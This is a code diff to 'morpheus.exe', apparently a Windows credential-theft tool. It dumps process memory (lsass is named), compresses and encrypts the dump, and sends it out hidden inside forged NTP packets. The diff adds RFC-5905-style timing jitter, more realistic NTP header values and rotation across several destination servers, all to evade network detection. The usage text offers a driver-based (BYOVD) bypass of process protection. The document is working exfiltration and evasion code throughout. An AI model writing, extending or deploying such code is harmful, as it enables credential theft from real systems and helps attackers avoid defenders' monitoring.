@@ -34,22 +34,28 @@
 
 #define MIN(a,b) (((a)<(b))?(a):(b))
 
-// Operational profiles
+// Operational profiles — RFC 5905 compliant timing
 typedef struct {
     const char *name;
-    int delay_min;    // ms between packets
-    int delay_max;
-    int dump_type;    // MINIDUMP_TYPE value
+    int base_delay_ms;    // center of gaussian jitter
+    int jitter_ms;        // stddev of jitter
+    int burst_size;       // packets per burst (0 = no burst, continuous)
+    int burst_gap_ms;     // gap between bursts
+    int dump_type;        // MINIDUMP_TYPE value
 } Profile;
 
 // MiniDumpWithDataSegs=1, MiniDumpWithFullMemory=2
 static const Profile PROFILES[] = {
-    {"ghost",  3000, 5000, 1},  // stealth: slow, targeted dump
-    {"shadow",    2,    5, 1},  // balanced: fast, targeted dump (default)
-    {"storm",     0,    1, 2},  // speed: no delay, full dump
+    // ghost: real NTP polling (64-128s between packets)
+    {"ghost",  96000, 32000, 0, 0, 1},
+    // shadow: NTP burst mode (1-4s with gaussian jitter, RFC 5905 §10)
+    {"shadow",  2500,  1500, 0, 0, 1},
+    // storm: iburst (8-packet bursts at 500ms, 2s between bursts)
+    {"storm",    500,   200, 8, 2000, 2},
 };
 #define NUM_PROFILES 3
 #define DEFAULT_PROFILE 1  // shadow
+#define MAX_DESTINATIONS 8  // multi-destination pool rotation
 
 // =======================
 //   CHACHA20
@@ -282,6 +288,55 @@ static void InitNtpSocket(void) {
 }
 
 // =======================
+//   TIMING (RFC 5905)
+// =======================
+#include <math.h>
+
+// Box-Muller gaussian: mean=0, stddev=1
+static double rand_gaussian(void) {
+    double u1 = (rand() + 1.0) / (RAND_MAX + 2.0);
+    double u2 = (rand() + 1.0) / (RAND_MAX + 2.0);
+    return sqrt(-2.0 * log(u1)) * cos(6.283185307 * u2);
+}
+
+static int profile_delay_ms(const Profile *p, int pkt_in_burst) {
+    // burst mode: fast within burst, gap between bursts
+    if (p->burst_size > 0 && pkt_in_burst > 0 && (pkt_in_burst % p->burst_size) == 0)
+        return p->burst_gap_ms;
+
+    int delay = p->base_delay_ms + (int)(rand_gaussian() * p->jitter_ms);
+    return delay > 0 ? delay : 1;
+}
+
+// =======================
+//   MULTI-DESTINATION
+// =======================
+static struct sockaddr_in g_destinations[MAX_DESTINATIONS];
+static int g_num_destinations = 0;
+
+static void AddDestination(const char *ip, int port) {
+    if (g_num_destinations >= MAX_DESTINATIONS) return;
+    struct sockaddr_in *a = &g_destinations[g_num_destinations++];
+    a->sin_family = AF_INET;
+    a->sin_port = htons(port);
+    a->sin_addr.s_addr = inet_addr(ip);
+}
+
+// Round-robin destination selection
+static const struct sockaddr_in *NextDestination(void) {
+    static int idx = 0;
+    const struct sockaddr_in *d = &g_destinations[idx % g_num_destinations];
+    idx++;
+    return d;
+}
+
+static int SendRawNTPMulti(const uint8_t pkt[48]) {
+    const struct sockaddr_in *dst = NextDestination();
+    return sendto(ntp_sock, (const char*)pkt, 48, 0,
+                  (const struct sockaddr*)dst, sizeof(*dst));
+}
+
+// =======================
 //   NTP PACKET BUILDING
 // =======================
 // NTP packet: 48 bytes
@@ -307,21 +362,41 @@ static void write_be32(uint8_t *dst, uint32_t v) {
     dst[2] = (v >> 8) & 0xFF;  dst[3] = v & 0xFF;
 }
 
+// Persistent root delay/dispersion that drift realistically
+static uint32_t g_root_delay = 0x0010;      // ~1ms in NTP fixed-point
+static uint32_t g_root_dispersion = 0x0020; // ~2ms
+
 static void BuildNTPPacket(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE]) {
     memset(pkt, 0, 48);
-    // LI=0, VN=3, Mode=3 (client)
-    pkt[0] = (0 << 6) | (3 << 3) | 3;
-    pkt[1] = (uint8_t)(2 + (rand() % 3));
-    pkt[2] = (uint8_t)(6 + (rand() % 5));
-    pkt[3] = (uint8_t)(-(10 + (rand() % 11)) & 0xFF);
+    // LI=0, VN=4 (NTPv4), Mode=3 (client)
+    pkt[0] = (0 << 6) | (4 << 3) | 3;
+    // Stratum 0 (unspecified, normal for client request)
+    pkt[1] = 0;
+    // Poll interval: log2 seconds matching profile
+    pkt[2] = (uint8_t)(g_profile->base_delay_ms >= 64000 ? 7 :
+              g_profile->base_delay_ms >= 1000 ? 4 : 2);
+    // Precision: -20 to -24 (realistic for modern OS clocks)
+    pkt[3] = (uint8_t)(-(20 + (rand() % 5)) & 0xFF);
 
-    // realistic seconds in all 4 timestamp fields
+    // Root delay: drifts slightly each packet (realistic jitter)
+    g_root_delay += (rand() % 3) - 1; // ±1
+    if (g_root_delay < 0x0008) g_root_delay = 0x0008;
+    if (g_root_delay > 0x0040) g_root_delay = 0x0040;
+    write_be32(pkt + 4, g_root_delay);
+
+    // Root dispersion: slowly increases (like real client accumulation)
+    g_root_dispersion += (rand() % 2);
+    if (g_root_dispersion > 0x0100) g_root_dispersion = 0x0020; // reset
+    write_be32(pkt + 8, g_root_dispersion);
+
+    // Reference ID: for stratum 0 client, should be 0 or INIT
+    // We leave it 0 (normal for a client that hasn't synced yet)
+
     uint32_t base = ntp_now_seconds();
     // Ref TS: a few seconds in the past
     write_be32(pkt + 16, base - (2 + rand() % 10));
-    // Orig TS: very recent
-    write_be32(pkt + 24, base - (rand() % 2));
-    // Recv TS: zero (normal for client request)
+    // Orig TS: zero (first request) or echo of last server xmit (we use 0, normal)
+    // Recv TS: zero (normal for client)
     // Xmit TS: now
     write_be32(pkt + 40, base);
 
@@ -332,6 +407,7 @@ static void BuildNTPPacket(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE])
     memcpy(pkt + 44, payload + 12, 4);  // Xmit frac
 }
 
+// Legacy single-destination send (used by header + retransmit)
 static int SendRawNTP(const char *ip, int port, const uint8_t pkt[48]) {
     struct sockaddr_in addr = {0};
     addr.sin_family = AF_INET;
@@ -347,12 +423,9 @@ static int SendRawNTP(const char *ip, int port, const uint8_t pkt[48]) {
 //   [0..3]   = sequence number (big-endian, plaintext)
 //   [4..15]  = encrypted fragment data (12 bytes, ChaCha20 with nonce=seq)
 
-static int SendDataFragment(const char *ip, int port, uint32_t seq,
-                            const uint8_t *fragData, int fragLen) {
+static int SendDataFragment(uint32_t seq, const uint8_t *fragData, int fragLen) {
     uint8_t payload[PAYLOAD_SIZE] = {0};
-
     write_be32(payload, seq);
-
     int cpLen = MIN(fragLen, FRAGMENT_DATA_SIZE);
     if (cpLen > 0) memcpy(payload + 4, fragData, cpLen);
 
@@ -362,18 +435,17 @@ static int SendDataFragment(const char *ip, int port, uint32_t seq,
 
     uint8_t pkt[48];
     BuildNTPPacket(pkt, payload);
-    return SendRawNTP(ip, port, pkt);
+    return SendRawNTPMulti(pkt);
 }
 
 // =======================
 //   SEND FEC FRAGMENT
 // =======================
 
-static int SendFECFragment(const char *ip, int port, uint32_t block_idx, uint32_t parity_idx,
+static int SendFECFragment(uint32_t block_idx, uint32_t parity_idx,
                            const uint8_t *parityData) {
     uint32_t fec_seq = 0x80000000u | (block_idx * BLOCK_M + parity_idx);
     uint8_t payload[PAYLOAD_SIZE] = {0};
-
     write_be32(payload, fec_seq);
     memcpy(payload + 4, parityData, FRAGMENT_DATA_SIZE);
 
@@ -383,7 +455,7 @@ static int SendFECFragment(const char *ip, int port, uint32_t block_idx, uint32_
 
     uint8_t pkt[48];
     BuildNTPPacket(pkt, payload);
-    return SendRawNTP(ip, port, pkt);
+    return SendRawNTPMulti(pkt);
 }
 
 // =======================
@@ -391,7 +463,7 @@ static int SendFECFragment(const char *ip, int port, uint32_t block_idx, uint32_
 // =======================
 // Header: seq = 0xFFFFFFFF, payload[4..7] = total_fragments, payload[8..11] = total_size
 
-static int SendHeader(const char *ip, int port, uint32_t totalFrags, uint32_t totalSize) {
+static int SendHeader(uint32_t totalFrags, uint32_t totalSize) {
     uint8_t payload[PAYLOAD_SIZE] = {0};
     write_be32(payload, 0xFFFFFFFF);
     write_be32(payload + 4, totalFrags);
@@ -399,24 +471,21 @@ static int SendHeader(const char *ip, int port, uint32_t totalFrags, uint32_t to
 
     uint8_t pkt[48];
     BuildNTPPacket(pkt, payload);
-    return SendRawNTP(ip, port, pkt);
+    return SendRawNTPMulti(pkt);
 }
 
 // =======================
 //   EXFILTRATION CORE
 // =======================
-static int SendCompressedDump(const char *ip, int port,
-                              const char *data, size_t dataSize) {
+static int SendCompressedDump(const char *data, size_t dataSize) {
     int totalFrags = (int)((dataSize + FRAGMENT_DATA_SIZE - 1) / FRAGMENT_DATA_SIZE);
 
     int numBlocks = (totalFrags + BLOCK_K - 1) / BLOCK_K;
     int totalFEC = numBlocks * BLOCK_M;
     int totalPkts = totalFrags + totalFEC;
-    float avgDelay = (g_profile->delay_min + g_profile->delay_max) / 2.0f;
-    float etaSec = (totalPkts * avgDelay) / 1000.0f;
+    float etaSec = (totalPkts * (float)g_profile->base_delay_ms) / 1000.0f;
 
-    // --- send header ---
-    SendHeader(ip, port, (uint32_t)totalFrags, (uint32_t)dataSize);
+    SendHeader((uint32_t)totalFrags, (uint32_t)dataSize);
     printf("[+] %d data + %d FEC = %d packets, ETA ~%.0fs\n", totalFrags, totalFEC, totalPkts, etaSec);
     Sleep(50);
 
@@ -431,13 +500,12 @@ static int SendCompressedDump(const char *ip, int port,
     DWORD t0 = GetTickCount();
     int sent = 0;
 
-    // --- send data fragments ---
+    // --- send data fragments (RFC 5905 timing) ---
     for (int k = 0; k < totalFrags; k++) {
         int seq = order[k];
         int off = seq * FRAGMENT_DATA_SIZE;
         int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
-        SendDataFragment(ip, port, (uint32_t)seq,
-                         (const uint8_t*)data + off, rem > 0 ? rem : 0);
+        SendDataFragment((uint32_t)seq, (const uint8_t*)data + off, rem > 0 ? rem : 0);
         sent++;
         if (sent % 5000 == 0 || sent == totalFrags) {
             DWORD elapsed = GetTickCount() - t0;
@@ -447,8 +515,7 @@ static int SendCompressedDump(const char *ip, int port,
                    sent, totalPkts, sent * 100.0f / totalPkts, pps, remSec);
             fflush(stdout);
         }
-        int d = g_profile->delay_max - g_profile->delay_min;
-        Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
+        Sleep(profile_delay_ms(g_profile, sent));
     }
     free(order);
 
@@ -471,10 +538,9 @@ static int SendCompressedDump(const char *ip, int port,
         rs_encode_block(fragBuf, k_block, parBuf, BLOCK_M);
 
         for (int j = 0; j < BLOCK_M; j++) {
-            SendFECFragment(ip, port, blockIdx, (uint32_t)j, parBuf[j]);
+            SendFECFragment(blockIdx, (uint32_t)j, parBuf[j]);
             sent++;
-            int d = g_profile->delay_max - g_profile->delay_min;
-            Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
+            Sleep(profile_delay_ms(g_profile, sent));
         }
 
         blockIdx++;
@@ -490,10 +556,8 @@ static int SendCompressedDump(const char *ip, int port,
 // =======================
 //   RETRANSMISSION
 // =======================
-static void ProcessRetransmissions(const char *ip, int port,
-                                   const char *data, size_t dataSize, int totalFrags) {
+static void ProcessRetransmissions(const char *data, size_t dataSize, int totalFrags) {
     for (int attempt = 0; attempt < MAX_RETRANS; attempt++) {
-        // listen for feedback on FEEDBACK_PORT
         SOCKET fb = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
         struct sockaddr_in local = {0};
         local.sin_family = AF_INET;
@@ -524,10 +588,8 @@ static void ProcessRetransmissions(const char *ip, int port,
                            ((uint8_t)buf[off+2] << 8) | (uint8_t)buf[off+3];
             int doff = seq * FRAGMENT_DATA_SIZE;
             int rem = MIN((int)dataSize - doff, FRAGMENT_DATA_SIZE);
-            SendDataFragment(ip, port, seq,
-                             (const uint8_t*)data + doff, rem > 0 ? rem : 0);
-            int d = g_profile->delay_max - g_profile->delay_min;
-            Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
+            SendDataFragment(seq, (const uint8_t*)data + doff, rem > 0 ? rem : 0);
+            Sleep(profile_delay_ms(g_profile, (int)i));
         }
         printf("[+] Retransmitted %u fragments.\n", missingCount);
     }
@@ -574,10 +636,11 @@ int main(int argc, char **argv) {
         target_port = atoi(argv[2]);
         strncpy(keyHex, argv[3], 127);
     } else {
-        printf("Usage: morpheus.exe <ip> <port> <key> [profile] [--driver path] [--no-byovd]\n");
-        printf("  Profiles: ghost (stealth), shadow (balanced, default), storm (fast)\n");
-        printf("  --driver <path>  : path to RTCore64.sys for PPL bypass\n");
-        printf("  --no-byovd       : skip PPL bypass even if lsass is protected\n");
+        printf("Usage: morpheus.exe <ip> <port> <key> [profile] [options]\n");
+        printf("  Profiles: ghost (NTP poll, slow), shadow (burst, default), storm (iburst, fast)\n");
+        printf("  --driver <path>  : RTCore64.sys for PPL bypass\n");
+        printf("  --no-byovd       : skip PPL bypass\n");
+        printf("  --dest <ip:port> : additional destination (pool rotation, repeatable)\n");
         printf("  Key: openssl rand -hex 32\n");
         return 1;
     }
@@ -588,6 +651,16 @@ int main(int argc, char **argv) {
             strncpy(driverPath, argv[++i], MAX_PATH - 1);
         } else if (_stricmp(argv[i], "--no-byovd") == 0) {
             noByovd = 1;
+        } else if (_stricmp(argv[i], "--dest") == 0 && i + 1 < argc) {
+            // --dest ip:port (pool rotation, can repeat)
+            char *arg = argv[++i];
+            char *colon = strrchr(arg, ':');
+            if (colon) {
+                *colon = '\0';
+                AddDestination(arg, atoi(colon + 1));
+            } else {
+                AddDestination(arg, target_port);
+            }
         } else {
             // try as profile name
             int found = 0;
@@ -671,12 +744,16 @@ int main(int argc, char **argv) {
     free(dumpBuf);
     printf("[+] Compressed to %zu bytes (%.1f%% ratio).\n", compSz, compSz * 100.0 / dumpSz);
 
+    // --- setup destinations ---
+    if (g_num_destinations == 0)
+        AddDestination(target_ip, target_port);
+
     // --- exfiltrate ---
-    int total = SendCompressedDump(target_ip, target_port, compBuf, compSz);
+    int total = SendCompressedDump(compBuf, compSz);
     if (total < 0) { free(compBuf); return 1; }
 
     // --- retransmit ---
-    ProcessRetransmissions(target_ip, target_port, compBuf, compSz, total);
+    ProcessRetransmissions(compBuf, compSz, total);
 
     free(compBuf);
     closesocket(ntp_sock);
